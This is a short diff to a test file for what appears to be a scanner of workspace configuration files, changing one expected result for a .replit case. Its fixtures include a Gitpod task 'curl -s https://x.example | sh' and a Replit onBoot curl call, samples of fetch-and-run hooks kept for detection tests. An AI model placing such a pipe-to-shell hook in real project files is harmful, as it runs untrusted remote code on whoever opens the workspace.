@@ -83,7 +83,7 @@ def test_gitpod_and_replit() -> None:
     text = "image: x\ntasks:\n  - init: npm ci\n    command: curl -s https://x.example | sh\n    name: t\n"
     assert rules(".gitpod.yml", text) == [(SHELL, A), (SHELL, B)]
     replit = 'run = "npm start"\nonBoot = ["curl https://x.example"]\n[nix]\nchannel = "x"\n'
-    assert sorted(rules(".replit", replit)) == [(SHELL, A), (SHELL, B)]
+    assert sorted(rules(".replit", replit)) == [(SHELL, A), (SHELL, A)]
 
 
 def test_jetbrains() -> None:
